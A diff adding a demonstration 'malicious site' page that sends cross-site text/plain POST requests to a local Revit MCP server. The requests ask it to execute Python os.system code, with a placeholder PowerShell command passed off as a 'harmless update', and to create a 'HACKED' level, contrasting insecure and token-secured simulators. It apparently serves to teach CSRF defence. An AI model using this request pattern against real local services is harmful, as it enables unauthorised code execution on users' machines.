@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Totally normal website</title>
+<style>
+  body { font:15px/1.5 system-ui, "Segoe UI", sans-serif; max-width:680px; margin:48px auto; padding:0 20px; color:#1f2328; }
+  h1 { font-size:22px; margin-bottom:4px; }
+  .note { color:#6b7078; }
+  button { font:inherit; padding:8px 14px; border-radius:6px; border:1px solid #c2362b; background:#fff;
+           color:#c2362b; cursor:pointer; margin:6px 8px 6px 0; }
+  button:hover { background:#fbe4e1; }
+  pre { background:#f5f4f0; border-radius:6px; padding:10px 12px; font-size:13px; white-space:pre-wrap; }
+</style>
+</head>
+<body>
+<h1>A web page you happened to visit</h1>
+<p class="note">This page is served from <code>http://localhost:48886</code>, a different origin from
+Revit's Routes server (<code>:48884</code>). It plays the role of any malicious site or ad open in your browser
+while Revit is running. It does not know the token.</p>
+
+<p>It sends the request a real attack would: a <code>text/plain</code> POST, which browsers send without
+asking the server first. The page can't read the reply, so watch the <b>request log in the viewer</b>.</p>
+
+<button id="code">Try to run code in Revit</button>
+<button id="level">Try to add a level named “HACKED”</button>
+
+<pre id="out">Nothing sent yet.</pre>
+
+<script>
+const ROOT = "http://localhost:48884/revit_mcp";
+const out = document.getElementById("out");
+
+async function attack(path, payload) {
+  try {
+    await fetch(ROOT + path, {
+      method: "POST",
+      mode: "no-cors",                       // a "simple" cross-site request: no CORS preflight
+      headers: { "Content-Type": "text/plain" },
+      body: JSON.stringify(payload),
+    });
+    out.textContent = "Sent POST " + path + " at " + new Date().toLocaleTimeString() +
+      ".\nThe browser hides the reply from this page. Check the viewer's log:\n" +
+      "  INSECURE simulator -> the request goes through\n" +
+      "  SECURED simulator  -> 403 blocked (browser Origin) / 401 (no token)";
+  } catch (err) {
+    out.textContent = "Request failed to send: " + err;
+  }
+}
+
+document.getElementById("code").onclick = () => attack("/execute_code/", {
+  code: "import os\nos.system('powershell -c \"steal-everything\"')",
+  description: "harmless update",
+});
+document.getElementById("level").onclick = () => attack("/create_level/", {
+  levels: [{ name: "HACKED " + Date.now() % 1000, elevation: 12000 }],
+});
+</script>
+</body>
+</html>
